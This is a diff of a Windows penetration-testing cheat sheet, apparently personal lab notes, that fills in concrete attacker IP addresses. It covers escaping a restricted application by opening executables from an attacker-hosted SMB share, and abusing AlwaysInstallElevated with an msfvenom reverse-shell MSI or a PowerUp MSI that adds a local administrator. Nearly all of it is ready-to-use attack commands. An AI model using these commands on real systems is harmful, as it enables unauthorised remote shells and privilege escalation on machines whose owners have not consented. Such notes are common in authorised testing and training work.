@@ -118,7 +118,7 @@ impacket-smbserver.py -smb2support share $(pwd)
 
 ### EXPLOIT (Target)
 1. Open the file dialog in the restricted app.
-2. Type the UNC path: `\\<ATTACKER_IP>\share`
+2. Type the UNC path: `\\172.16.5.200\share`
 3. Change "File Type" to **All Files (*.*)**.
 4. Right-click `Explorer++.exe` (or a custom `pwn.exe` that calls `cmd.exe`) and select **Open**.
 
@@ -161,7 +161,7 @@ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 ### EXPLOIT
 ```powershell
 # 1. On Attack Machine: Generate malicious MSI
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f msi > pwn.msi
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.25 LPORT=4444 -f msi > pwn.msi
 # OR use PowerUp:
 # Write-UserAddMSI (Creates UserAdd.msi to add a local admin)
 
